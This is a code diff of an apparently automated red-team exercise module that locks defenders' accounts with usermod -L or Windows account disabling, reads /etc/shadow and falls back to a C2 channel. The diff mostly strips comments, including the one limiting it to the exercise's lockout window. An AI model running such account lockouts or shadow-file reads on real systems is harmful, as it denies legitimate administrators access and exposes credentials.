@@ -1,5 +1,3 @@
-"""lockout — take blue's own logins away, in the ROE's lockout window only."""
-
 import re
 import shlex
 
@@ -9,7 +7,6 @@ from .base import Effect, Result, can_root, register
 from .block_port import run_root_script
 from .takedown import windows_admin
 
-# "<status> <user>" per account, from either OS's read-back.
 STATUS_RE = re.compile(r"^([LUN])\s+(\S+)\s*$", re.M)
 LOCKED, UNLOCKED, MISSING = "L", "U", "N"
 
@@ -20,8 +17,6 @@ NEVER = ("root",)
 
 
 def off_limits(user, fh, windows=False):
-    """On Windows the box account is red's SSH path, so it is NOT excluded here —
-    the channel rule in `_plan` decides."""
     user = (user or "").strip()
     if not user:
         return True
@@ -94,11 +89,8 @@ class Lockout(Effect):
         if isinstance(requested, str):
             requested = [requested]
         fh = ctx.world.foothold(ip)
-        # On Windows the box account is the defender's ONLY path onto the box (the blue
-        # kit's ./mybox ssh runs as it), so disabling it ends the defence instead of
-        # pressuring it — a human team has console, the agent does not. On Linux
-        # `usermod -L` locks only the password and blue keeps its key path, so there the
-        # box account stays a target.
+        # On Windows the box account is the defender's ONLY path onto the box (the blue kit's ./mybox ssh runs as it), so disabling it ends the defence instead of pressuring it — a human team has console, the agent does not.
+        # On Linux `usermod -L` locks only the password and blue keeps its key path, so there the box account stays a target.
         box_account = None if windows else ctx.intel.box_username()
         out = []
         if requested:
@@ -139,8 +131,6 @@ class Lockout(Effect):
                         "account on Windows)")
         return users, ""
 
-    # -- the body --------------------------------------------------------------
-
     def run(self, ctx, params):
         ip = params["ip"]
         fh = ctx.world.foothold(ip)
@@ -159,9 +149,7 @@ class Lockout(Effect):
         status, why = (self._windows(ctx, ip, fh, users) if windows
                        else self._linux(ctx, ip, fh, users))
         if status is None:
-            # The lock commands may or may not have landed (the read-back is what
-            # failed), so the undo recipe still goes in — an `usermod -U` /
-            # `/active:yes` on an account that was never locked is a no-op.
+            # The lock commands may or may not have landed (the read-back is what failed), so the undo recipe still goes in — an `usermod -U` / `/active:yes` on an account that was never locked is a no-op.
             restore, artifact = self._records(ip, users, users, windows)
             return Result(False, why, data={"users": users}, restore=restore,
                           artifacts=[artifact], installed=True)
@@ -169,8 +157,6 @@ class Lockout(Effect):
 
     def _linux(self, ctx, ip, fh, users):
         add = "; ".join(f"usermod -L {shlex.quote(u)} 2>/dev/null" for u in users)
-        # Read the shadow hash back: `usermod -L` prefixes `!`, an account with no
-        # password at all is `*`/empty — both mean no password login is possible.
         read = ("for u in " + " ".join(shlex.quote(u) for u in users) + "; do "
                 "h=$(grep \"^$u:\" /etc/shadow 2>/dev/null | cut -d: -f2); "
                 "if [ -z \"$h\" ]; then echo \"N $u\"; "
@@ -204,7 +190,6 @@ class Lockout(Effect):
                 return status, ""
         except Exception as exc:
             error = f"{type(exc).__name__}: {exc}"
-        # Fall back to C2 if the Windows SSH login path is closed.
         status = parse_status(self._via_channel(ctx, ip, script))
         if status:
             return status, ""
@@ -215,7 +200,6 @@ class Lockout(Effect):
 
     @staticmethod
     def _via_channel(ctx, ip, script):
-        """The same command through the live C2 channel; empty when there is no channel."""
         c2 = getattr(ctx, "c2", None)
         if c2 is None:
             return ""
@@ -227,7 +211,6 @@ class Lockout(Effect):
         return str(outcome.get("output") or "") if outcome.get("ok") else ""
 
     def _records(self, ip, attempted, locked, windows):
-        """(restore, artifact) for the accounts a lockout touched."""
         undo = ([f"net user {u} /active:yes" for u in locked] if windows
                 else [f"usermod -U {u}" for u in locked])
         restore = {
@@ -239,9 +222,6 @@ class Lockout(Effect):
         artifact = {"ip": ip, "kind": f"impact-{self.id}",
                     "detail": (f"locked {len(locked)} login account(s) on {ip}: "
                                f"{locked or 'none'} (attempted {attempted})"),
-                    # No check_cmd: reading the shadow entry back needs root, and a
-                    # check that fails for the wrong reason marks the artifact dead
-                    # — which switches off every pressure candidate on the box.
                     "check_cmd": None, "paths": []}
         return restore, artifact
 
@@ -259,8 +239,6 @@ class Lockout(Effect):
 
         if not locked:
             if all(status.get(u, MISSING) == MISSING for u in users):
-                # The box has none of them (a Windows box carries only its box account,
-                # which is never a target): stop bidding for it, like rotate_credlist.
                 ctx.world.mark_effect_unavailable(
                     ip, self.id, "no lockable account exists on the box")
             return Result(False, f"no account could be locked on {ip} "
@@ -268,8 +246,7 @@ class Lockout(Effect):
         ctx.world.note(ip, f"lockout: locked {locked} on {ip}")
         detail = (f"locked {len(locked)} login account(s) on {ip}: {locked}")
         if refused:
-            # A partial lockout is a failed objective, but the mutation is real —
-            # report ok=False with the box changed so the record still lands.
+            # A partial lockout is a failed objective, but the mutation is real — report ok=False with the box changed so the record still lands.
             return Result(False, f"only part of the lockout held on {ip}: "
                                  f"{refused} still have a usable password",
                           data=data, restore=restore, artifacts=[artifact],
@@ -286,9 +263,6 @@ class Lockout(Effect):
 
     @staticmethod
     def _any_password_caveat(ctx, ip):
-        """A locked password is not the whole login path on a box whose PAM stack
-        accepts anything (nakon plants pam_permit). Say so instead of implying
-        blue is fully locked out."""
         try:
             vulns = " ".join(ctx.intel.hints_for(ip).get("vulns") or []).lower()
         except Exception:
